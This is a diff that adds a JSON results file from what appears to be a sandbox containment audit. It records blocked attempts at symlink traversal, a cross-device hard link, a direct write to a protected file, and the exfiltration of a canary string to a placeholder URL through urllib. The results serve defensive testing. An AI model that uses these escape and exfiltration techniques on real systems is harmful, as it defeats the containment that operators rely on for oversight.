@@ -1,0 +1,73 @@
+{
+  "symlink_traversal": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "with open(link, \"a\") as f:",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/home/acer/day24-audit-srt-wxj49qox/workspace/evil_symlink'"
+      }
+    ],
+    "fixture_bytes": "day24-link-fixture\n",
+    "devices": [
+      2096,
+      2096
+    ]
+  },
+  "hard_link": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "make_link(OUTSIDE, link)",
+        "type": "OSError",
+        "errno": 18,
+        "name": "EXDEV",
+        "http_code": null,
+        "message": "[Errno 18] Invalid cross-device link: '/home/acer/day24-audit-srt-wxj49qox/outside-link-fixture.txt' -> '/home/acer/day24-audit-srt-wxj49qox/workspace/evil_hardlink'"
+      }
+    ],
+    "fixture_bytes": "day24-link-fixture\n",
+    "devices": [
+      2096,
+      2096
+    ]
+  },
+  "direct_write": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "return os.open(path, flags | getattr(os, \"O_NOFOLLOW\", 0) | os.O_NONBLOCK)",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/home/acer/day24-audit-srt-wxj49qox/d24-write-fixture.txt'"
+      },
+      {
+        "operation": "with open(path, \"r+b\", opener=open_fixture) as fixture:",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/home/acer/day24-audit-srt-wxj49qox/d24-write-fixture.txt'"
+      }
+    ],
+    "fixture_bytes": "day24-direct-write:0\n"
+  },
+  "exfiltration": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)",
+        "type": "HTTPError",
+        "errno": null,
+        "name": null,
+        "http_code": 403,
+        "message": "HTTP Error 403: Forbidden"
+      }
+    ]
+  }
+}
